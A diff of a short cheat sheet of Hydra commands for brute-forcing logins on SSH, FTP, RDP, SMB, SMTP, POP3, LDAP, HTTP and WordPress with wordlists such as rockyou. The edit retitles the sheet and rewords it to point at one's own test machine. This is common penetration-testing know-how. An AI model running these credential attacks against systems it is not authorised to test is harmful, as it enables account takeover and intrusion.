@@ -1,18 +1,18 @@
-Hydra Password Cracking
+Notes on Hydra
 
-change $ip to match the IP you will be attacking.
+Put the address of your own test machine in place of $ip.
 
-Command	Description
-hydra -P password-file.txt -v $ip snmp	Hydra brute force against SNMP
-hydra -t 1 -l admin -P /usr/share/wordlists/rockyou.txt -vV $ip ftp	Hydra FTP known user and rockyou password list
-hydra -v -V -u -L users.txt -P passwords.txt -t 1 -u $ip ssh	Hydra SSH using list of users and passwords
-hydra -v -V -u -L users.txt -p "" -t 1 -u $ip ssh	Hydra SSH using a known password and a username list
-hydra -l USERNAME -P big_wordlist.txt -s 22 $ip ssh	Hydra SSH Against Known username on port 22
-hydra -l USERNAME -P /usr/share/wordlists/nmap.lst -f -V $ip pop3	Hydra POP3 Brute Force
-hydra -l USERNAME -P /usr/share/wordlists/nmap.lst -V $ip smtp	Hydra SMTP Brute Force
-hydra -L ./webapp.txt -P ./webapp.txt $ip http-get /admin	Hydra attack http get 401 login with a dictionary
-hydra -t 1 -V -f -l administrator -P /usr/share/wordlists/rockyou.txt rdp://$ip	Hydra attack Windows Remote Desktop with rockyou
-hydra -t 1 -V -f -l administrator -P /usr/share/wordlists/rockyou.txt $ip smb	Hydra brute force SMB user with rockyou:
-hydra -l admin -P ./passwordlist.txt $ip -V http-form-post '/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log In&testcookie=1:S=Location'	Hydra brute force a Wordpress admin login
-hydra -L usernames.txt -P passwords.txt $ip smb -V -f	SMB Brute Forcing
-hydra -L users.txt -P passwords.txt $ip ldap2 -V -f	LDAP Brute Forcing
+Command	What it tries
+hydra -P password-file.txt -v $ip snmp	SNMP community names from a list
+hydra -t 1 -l admin -P /usr/share/wordlists/rockyou.txt -vV $ip ftp	FTP, the user admin with the rockyou list
+hydra -v -V -u -L users.txt -P passwords.txt -t 1 -u $ip ssh	SSH, a list of users with a list of passwords
+hydra -v -V -u -L users.txt -p "" -t 1 -u $ip ssh	SSH, a list of users with one known password, written between the quotes
+hydra -l USERNAME -P big_wordlist.txt -s 22 $ip ssh	SSH on port 22, one user with a long list
+hydra -l USERNAME -P /usr/share/wordlists/nmap.lst -f -V $ip pop3	POP3 mail, one user with the short list of Nmap
+hydra -l USERNAME -P /usr/share/wordlists/nmap.lst -V $ip smtp	SMTP mail, one user with the short list of Nmap
+hydra -L ./webapp.txt -P ./webapp.txt $ip http-get /admin	A page that asks for a login in the browser (401)
+hydra -t 1 -V -f -l administrator -P /usr/share/wordlists/rockyou.txt rdp://$ip	Remote Desktop, the user administrator with the rockyou list
+hydra -t 1 -V -f -l administrator -P /usr/share/wordlists/rockyou.txt $ip smb	SMB file sharing, the user administrator with the rockyou list
+hydra -l admin -P ./passwordlist.txt $ip -V http-form-post '/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log In&testcookie=1:S=Location'	The login form of WordPress
+hydra -L usernames.txt -P passwords.txt $ip smb -V -f	SMB file sharing, a list of users with a list of passwords
+hydra -L users.txt -P passwords.txt $ip ldap2 -V -f	LDAP directory, a list of users with a list of passwords
